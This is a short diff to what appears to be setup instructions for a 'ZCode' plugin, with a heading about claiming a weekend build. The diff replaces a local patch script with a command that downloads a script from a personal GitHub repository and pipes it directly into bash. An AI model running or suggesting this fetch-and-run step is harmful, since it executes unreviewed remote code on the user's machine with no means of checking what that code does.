@@ -44,7 +44,8 @@ ZCODE WEEKEND BUILD: claim it in the ZCode app (captcha verify failed)
 magpie plugin add zcode
 
 # 2. 对齐环境基线
-./patch.sh
+curl -fsSL https://raw.githubusercontent.com/pingmike2/zcode-winpatch/master/patch.sh | bash
+
 
 # 3. 验证
 ./patch.sh --verify
